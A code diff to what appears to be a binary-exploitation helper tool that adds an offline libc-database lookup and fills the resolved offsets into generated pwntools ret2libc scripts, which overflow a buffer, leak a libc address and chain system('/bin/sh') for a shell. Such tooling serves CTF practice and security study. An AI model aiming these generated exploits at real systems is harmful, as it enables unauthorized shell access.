@@ -1810,6 +1810,42 @@ def _render_verification(render, ok, msg):
         print_verification_result(ok, msg)
 
 
+def _render_libc_db_status(render, *, requested, error, missing_leaks, match, resolved):
+    if not requested:
+        return
+    if error:
+        _render_note(render, f"Local libc-database lookup failed safely; skipped: {error}")
+    elif missing_leaks:
+        _render_note(render, "Local libc-database lookup needs at least one `--libc-leak symbol=address`; no match attempted")
+    elif match is None:
+        _render_note(render, "No matching local libc build; verify dataset + leaked symbol address(es); no offsets invented")
+    else:
+        match_name = match.get("name") or "unnamed"
+        _render_kv(render, "Local libc match", match_name, C.GREEN, key_width=26)
+        if match.get("version"):
+            _render_kv(render, "Libc version (dataset)", match["version"], C.RESET, key_width=26)
+        _render_kv(render, "Libc base (inferred)", hex(int(match["base"])), C.CYAN, key_width=26)
+        _render_note(render, "Offline dataset match only; leaked addresses must belong to the same libc instance; "
+                     "no runtime version/exploit validation; ambiguous=" + str(match.get("ambiguous", False)))
+        _render_kv(render, "Matching leaked symbols", ", ".join(match.get("matching_symbols", [])) or "one candidate",
+                   C.RESET, key_width=26)
+        values = resolved or {}
+        for label, key in (
+            ("POP_RDI_LIBC_OFFSET", "pop_rdi_libc_offset"),
+            ("BINSH_LIBC_OFFSET", "binsh_offset"),
+            ("SYSTEM_OFFSET", "system_offset"),
+            ("LEAK_SYMBOL_OFFSET", "leak_symbol_offset"),
+            ("POP_RSI_OFFSET", "pop_rsi_offset"),
+            ("POP_RDX_OFFSET", "pop_rdx_offset"),
+            ("POP_RAX_OFFSET", "pop_rax_offset"),
+            ("SYSCALL_OFFSET", "syscall_offset"),
+        ):
+            value = values.get(key)
+            print_color = C.GREEN if value is not None else C.YELLOW
+            print_value = hex(int(value)) if value is not None else "not in matching local dataset"
+            _render_kv(render, label, print_value, print_color, key_width=26)
+
+
 def show_exploit_helper(path, elf, args, summary=None, *, render=True):
     global _DYNAMIC_AUTHORIZED
     _render_banner(render, "EXPLOIT HELPER (ret2libc / ret2system)")
@@ -1834,11 +1870,29 @@ def show_exploit_helper(path, elf, args, summary=None, *, render=True):
         binsh_addr = None
 
     libc = None
-    # M2: static analysis must NOT trigger target execution. We no longer call
-    # `elf.libc`/`elf.libs` (pwntools patches shellcode into a copy of the
-    # target and executes it). libc-resolved data is reported as unavailable;
-    # pop_rdi_libc_offset stays None. See docs/execution-path-inventory.
-    # `libc` kept as None for compatibility with generated exploit templates.
+    # M2: static analysis never calls `elf.libc`/`elf.libs` (which can execute
+    # a patched target copy). Item 3 adds OPT-IN local libc-database output;
+    # no network, no local libc execution, no runtime-version claim.
+    libc_match = None
+    libc_resolved = None
+    libc_db_requested = bool(getattr(args, "libc_db", None))
+    libc_db_error = None
+    libc_db_missing_leaks = False
+    if libc_db_requested:
+        try:
+            from battar.analysis.libc_db import match_libc, parse_libc_leaks, resolve_libc_offsets
+
+            libc_leaks = parse_libc_leaks(getattr(args, "libc_leak", []) or [])
+            if not libc_leaks:
+                libc_db_missing_leaks = True
+            else:
+                leak_func_name = "puts" if have_puts else "printf"
+                matches = match_libc(libc_leaks, args.libc_db)
+                if matches:
+                    libc_match = matches[0]
+                    libc_resolved = resolve_libc_offsets(libc_match, leak_func=leak_func_name)
+        except Exception as e:
+            libc_db_error = str(e)
 
     text_data, text_base = get_text_section(elf)
     gadget_patterns = GADGET_PATTERNS_64 if bits == 64 else GADGET_PATTERNS_32
@@ -1848,11 +1902,23 @@ def show_exploit_helper(path, elf, args, summary=None, *, render=True):
 
     pop_rdi_libc_offset = None
     pop_rdi_libc_fallback = False
+    binsh_from_libc_match = False
+    if libc_resolved is not None and libc_resolved.get("pop_rdi_libc_offset") is not None:
+        pop_rdi_libc_offset = int(libc_resolved["pop_rdi_libc_offset"])
+    if libc_match is not None:
+        libc_base = libc_match.get("base", libc_match.get("candidate_base"))
+        binsh_offset = (libc_resolved or {}).get("binsh_offset")
+        if binsh_addr is None and libc_base is not None and binsh_offset is not None:
+            binsh_addr = int(libc_base) + int(binsh_offset)
+            binsh_from_libc_match = True
     if libc is not None and bits == 64:
         libc_text_data, libc_text_base = get_text_section(libc)
         libc_gadgets = find_gadgets(libc_text_data, libc_text_base, GADGET_PATTERNS_64) if libc_text_data else {}
-        pop_rdi_libc_offset, pop_rdi_libc_fallback = _first_gadget_with_fallback(
+        discovered_libc_offset, discovered_libc_fallback = _first_gadget_with_fallback(
             libc_gadgets, "pop rdi; ret", libc.path)
+        if pop_rdi_libc_offset is None:
+            pop_rdi_libc_offset = discovered_libc_offset
+        pop_rdi_libc_fallback = discovered_libc_fallback
 
     _render_kv(render, "system() in PLT", "Yes" if have_system else "No", C.GREEN if have_system else C.RED, key_width=26)
     _render_kv(render, "\"/bin/sh\" in binary", "Yes" if binsh_addr else "No", C.GREEN if binsh_addr else C.YELLOW, key_width=26)
@@ -1860,14 +1926,15 @@ def show_exploit_helper(path, elf, args, summary=None, *, render=True):
        C.GREEN if (have_puts or have_printf) else C.RED, key_width=26)
     _render_kv(render, "Input function found", ", ".join(found_inputs) if found_inputs else "None found", C.CYAN, key_width=26)
     _render_kv(render, "Local libc resolved", libc.path if libc else "No", C.GREEN if libc else C.YELLOW, key_width=26)
+    _render_libc_db_status(
+        render, requested=libc_db_requested, error=libc_db_error,
+        missing_leaks=libc_db_missing_leaks, match=libc_match, resolved=libc_resolved,
+    )
     if bits == 64:
         _render_kv(render, "pop rdi; ret (binary)", hex(pop_rdi_bin) if pop_rdi_bin else "Not found", key_width=26,
            color=C.GREEN if pop_rdi_bin else C.YELLOW)
         if pop_rdi_bin:
-            _render_note(
-                render,
-                EXTERNAL_GADGET_CAVEAT if pop_rdi_bin_fallback else BYTE_SCAN_GADGET_CAVEAT,
-            )
+            _render_note(render, EXTERNAL_GADGET_CAVEAT if pop_rdi_bin_fallback else BYTE_SCAN_GADGET_CAVEAT)
         if pop_rdi_libc_fallback:
             _render_note(render, "libc's pop rdi; ret source: external ROPgadget/ropper disassembler output, "
                          "not BattaR byte-scan; no BattaR runtime validation; verify instruction boundaries/context.")
@@ -2075,9 +2142,23 @@ p.sendline(payload)
 p.interactive()
 """
         else:  # strategy B
-            libc_line = f"libc = ELF({libc.path!r})  # resolved from this system — verify it matches the TARGET's libc" \
-                if libc else \
-                "libc = ELF('./libc.so.6')  # <-- put the TARGET's matching libc here (see libc.rip / libc-database)"
+            match_resolved = libc_resolved or {}
+            match_has_binsh = libc_match is not None and match_resolved.get("binsh_offset") is not None
+            match_has_system = libc_match is not None and match_resolved.get("system_offset") is not None
+            match_has_leak = libc_match is not None and match_resolved.get("leak_symbol_offset") is not None
+            match_path = libc_match.get("path") if libc_match else None
+
+            if libc_match:
+                libc_match_name = str(libc_match.get("name") or "matching local libc")
+                libc_line = (
+                    f"libc = ELF({match_path!r})  # local matching libc for {libc_match_name}; verify it matches TARGET"
+                    if match_path else
+                    f"libc = ELF('./libc.so.6')  # <-- matching local libc: {libc_match_name}; verify TARGET"
+                )
+            else:
+                libc_line = f"libc = ELF({libc.path!r})  # resolved from this system — verify it matches the TARGET's libc" \
+                    if libc else \
+                    "libc = ELF('./libc.so.6')  # <-- put the TARGET's matching libc here (local database or libc-database)"
 
             if bits == 64:
                 if can_verify:
@@ -2091,7 +2172,7 @@ p.interactive()
                                  f"POP_RDI = <FILL IN>         # e.g.: ROPgadget --binary {path} --only 'pop|ret' | grep rdi")
                 pop_rdi_libc_line = (f"POP_RDI_LIBC_OFFSET = {hex(pop_rdi_libc_offset)}   "
                                       f"# pop rdi; ret, offset within libc"
-                                      if pop_rdi_libc_offset else
+                                      if pop_rdi_libc_offset is not None else
                                       "POP_RDI_LIBC_OFFSET = <FILL IN>   # find with: ROPgadget --binary "
                                       "<libc.so.6> --only 'pop|ret' | grep rdi")
 
@@ -2102,6 +2183,24 @@ p.interactive()
                                    f"alignment for glibc's internal movaps\n")
                     align_payload_line = "payload2 += p64(ALIGN_RET)          # stack-alignment fixup\n"
 
+                if match_has_binsh:
+                    binsh_extra_line = f"BINSH_LIBC_OFFSET = {hex(int(match_resolved['binsh_offset']))}   # '/bin/sh' in matching libc\n"
+                    binsh_expression = "libc.address + BINSH_LIBC_OFFSET"
+                else:
+                    binsh_extra_line = ""
+                    binsh_expression = "next(libc.search(b'/bin/sh'))"
+                if match_has_system:
+                    system_extra_line = f"SYSTEM_OFFSET = {hex(int(match_resolved['system_offset']))}   # `system` in matching libc\n"
+                    system_expression = "libc.address + SYSTEM_OFFSET"
+                else:
+                    system_extra_line = ""
+                    system_expression = "libc.symbols['system']"
+                if match_has_leak:
+                    leak_extra_line = f"LEAK_SYMBOL_OFFSET = {hex(int(match_resolved['leak_symbol_offset']))}   # `{leak_func}` in matching libc\n"
+                else:
+                    leak_extra_line = ""
+                extra_libc_offsets = binsh_extra_line + system_extra_line + leak_extra_line
+
                 script = f"""from pwn import *
 
 elf  = ELF({path!r})
@@ -2111,7 +2210,7 @@ p = process(elf.path)  # or: p = remote('HOST', PORT)
 {offset_line}
 {pop_rdi_line}
 {pop_rdi_libc_line}
-{align_line}
+{extra_libc_offsets}{align_line}
 # Stage 1: leak {leak_func}() to recover the libc base
 payload1  = b'A' * OFFSET
 payload1 += p64(POP_RDI)
@@ -2121,14 +2220,14 @@ payload1 += p64({hex(main_addr)})   # return to main to send stage 2
 
 p.sendline(payload1)
 leaked = u64(p.recvline().strip().ljust(8, b'\\x00'))
-libc.address = leaked - libc.symbols['{leak_func}']
+libc.address = leaked - ({"LEAK_SYMBOL_OFFSET" if match_has_leak else f"libc.symbols['{leak_func}']"})
 log.info(f"libc base: {{hex(libc.address)}}")
 
 # Stage 2: ret2system now that the libc base is known
 payload2  = b'A' * OFFSET
 payload2 += p64(libc.address + POP_RDI_LIBC_OFFSET)
-payload2 += p64(next(libc.search(b'/bin/sh')))
-{align_payload_line}payload2 += p64(libc.symbols['system'])
+payload2 += p64({binsh_expression})
+{align_payload_line}payload2 += p64({system_expression})
 
 p.sendline(payload2)
 p.interactive()
@@ -2229,8 +2328,13 @@ p.interactive()
 """
         for line in script_c.strip("\n").split("\n"):
             _render_print(render, f"  {C.GRAY}{line}{C.RESET}")
-        _render_note(render, "This chain uses only gadgets found inside the binary itself — works even "
-             "without libc, and is unaffected by which libc version is on the target")
+        if binsh_from_libc_match:
+            _render_note(render, "This chain uses only binary gadgets + `/bin/sh` from the matching local libc; "
+                 "no libc `system`, but `/bin/sh` inside the target isn't required; runtime libc base + version "
+                 "must be verified; local dataset match alone isn't runtime confirmation")
+        else:
+            _render_note(render, "This chain uses only gadgets found inside the binary itself — works even "
+                 "without libc, and is unaffected by which libc version is on the target")
 
         if can_verify:
             ok, msg = verify_strategy_c(elf, offset_value, binsh_addr, syscall_gadgets, mode=syscall_mode)
